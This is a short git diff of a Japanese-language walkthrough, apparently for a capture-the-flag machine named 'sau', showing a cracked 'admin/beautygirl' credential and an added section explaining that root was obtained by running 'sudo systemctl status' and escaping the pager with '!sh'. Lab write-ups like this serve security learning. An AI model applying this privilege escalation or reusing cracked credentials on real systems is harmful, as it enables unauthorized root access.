@@ -154,4 +154,14 @@ Press 'q' or Ctrl-C to abort, almost any other key for status
 Session completed
 ```
 
-admin/beautygirl ということらしい
+admin/beautygirl ということらしいが・・・。
+
+### 大きな勘違い
+
+sudoをつけて実行する必要があった。
+あとは、shを実行すればroot権限が取れた。
+
+```victim
+puma@sau:~$ sudo /usr/bin/systemctl status trail.service
+!sh
+```
